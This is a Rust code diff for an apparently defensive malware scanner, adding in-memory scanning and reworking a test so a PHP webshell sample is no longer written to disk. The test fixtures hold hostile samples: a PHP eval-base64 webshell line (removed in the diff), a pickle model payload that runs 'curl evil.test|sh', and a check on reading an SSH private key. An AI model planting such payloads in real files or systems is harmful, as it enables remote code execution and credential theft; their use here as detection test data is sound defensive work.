@@ -24,6 +24,8 @@ use usn_db::UsnDatabase;
 use usn_intel::YaraEngine;
 use walkdir::WalkDir;
 
+pub mod fixtures;
+
 /// Standard EICAR antivirus test string (constructed at runtime so host AV tools don't flag source code).
 pub fn eicar_test_payload() -> Vec<u8> {
     let parts = [
@@ -206,8 +208,16 @@ impl SbkScanner {
         let Ok(bytes) = fs::read(path) else {
             return vec![];
         };
+        self.scan_bytes(path, &bytes)
+    }
 
-        let hash = blake3_hex(&bytes);
+    /// Scan in-memory content as if it were the file at `path` (the path is used for
+    /// reporting and extension-based model checks only; nothing is read or written).
+    pub fn scan_bytes(&self, path: &Path, bytes: &[u8]) -> Vec<Detection> {
+        if bytes.len() > 16 * 1024 * 1024 {
+            return vec![];
+        }
+        let hash = blake3_hex(bytes);
         let mut out = Vec::new();
 
         // Stage 1: O(1) BLAKE3 Hash Filter
@@ -224,13 +234,13 @@ impl SbkScanner {
 
         // Stage 2: AI Model Backdoor Inspection (.pt, .pth, .pkl, .pickle, .bin)
         if is_pickle_model_ext(path) {
-            if let Some(det) = scan_pickle_model_bytes(path, &bytes, &hash) {
+            if let Some(det) = scan_pickle_model_bytes(path, bytes, &hash) {
                 out.push(det);
             }
         }
 
         // Stage 3: Text / Script / Polymorphic Invariant Pattern Inspection
-        if let Ok(text) = std::str::from_utf8(&bytes) {
+        if let Ok(text) = std::str::from_utf8(bytes) {
             for (id, cat, level, re, desc) in &self.patterns {
                 if re.is_match(text) {
                     out.push(Detection {
@@ -246,7 +256,7 @@ impl SbkScanner {
         }
 
         // Stage 4: Compiled YARA (`.yar`) Multi-Family Rule Engine (Rootkits, MCP Poisoning, UPX ELF, Multi-lang Webshells)
-        for ym in self.yara.scan_bytes(&bytes) {
+        for ym in self.yara.scan_bytes(bytes) {
             let level = match ym.severity.as_str() {
                 "CRITICAL" => ThreatLevel::Critical,
                 "MEDIUM" => ThreatLevel::Medium,
@@ -789,26 +799,28 @@ mod tests {
         let eicar_file = dir.join("test_eicar.txt");
         fs::write(&eicar_file, eicar_test_payload()).unwrap();
 
-        let webshell = dir.join("shell.php");
-        fs::write(&webshell, "<?php eval(base64_decode($_POST['x'])); ?>").unwrap();
-
         let bad_model = dir.join("trojan_weights.pt");
         fs::write(&bad_model, b"\x80\x04cposix\nsystem\n(Vcurl evil.test|sh\ntR.").unwrap();
 
         let scanner = SbkScanner::new();
         let report = scanner.scan_directory(&dir, 2);
         assert!(report.detections.iter().any(|d| d.rule_id == "SBK-HASH-MATCH"));
-        assert!(report.detections.iter().any(|d| d.rule_id == "SBK-WEBSHELL-PHP"));
+        // PHP sample is checked in memory so host AV never sees it on disk.
+        let php_dets = scanner.scan_bytes(
+            &dir.join("shell.php"),
+            &crate::fixtures::php_webshell(crate::fixtures::PhpSample::EvalB64PostX),
+        );
+        assert!(php_dets.iter().any(|d| d.rule_id == "SBK-WEBSHELL-PHP"));
         assert!(report.detections.iter().any(|d| d.rule_id == "SBK-AI-MODEL-RCE"));
 
         // Quarantine & 1-Click Rollback
         let vault = QuarantineVault::open(dir.join("vault"), [0x77u8; 32], CryptoTier::StandardAes).unwrap();
-        let rec = vault.quarantine_file(&webshell, "SBK-WEBSHELL-PHP").unwrap();
-        assert!(!webshell.exists());
+        let rec = vault.quarantine_file(&bad_model, "SBK-AI-MODEL-RCE").unwrap();
+        assert!(!bad_model.exists());
 
         let restored = vault.restore_item(&rec.id).unwrap();
-        assert_eq!(restored, webshell);
-        assert!(webshell.exists());
+        assert_eq!(restored, bad_model);
+        assert!(bad_model.exists());
 
         // Agent Firewall check
         let v = evaluate_agent_action("read_file", "/home/server/.ssh/id_ed25519");
